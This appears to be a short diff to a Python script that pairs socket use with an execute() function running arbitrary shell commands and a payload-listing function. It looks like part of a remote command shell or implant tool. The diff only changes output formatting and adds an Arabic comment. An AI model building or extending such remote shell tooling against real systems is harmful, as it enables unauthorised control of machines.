@@ -1,4 +1,3 @@
-
 #!/usr/bin/env python3
 import socket
 import subprocess
@@ -13,12 +12,16 @@ END_MARKER = b"<<<END_OF_OUTPUT>>>"
 
 def execute(cmd, timeout=600):
     try:
+        # استخدم stderr=subprocess.STDOUT عشان نضمن إن كل حاجة تظهر
         r = subprocess.run(cmd, shell=True, capture_output=True, text=True, timeout=timeout)
-        return r.stdout + r.stderr
+        out = r.stdout + r.stderr
+        if not out.strip():
+            return "[+] Command executed (no output)\n"
+        return out
     except subprocess.TimeoutExpired:
-        return "[!] Timeout"
+        return "[!] Timeout\n"
     except Exception as e:
-        return f"[!] Error: {e}"
+        return f"[!] Error: {e}\n"
 
 def list_payloads():
     try:
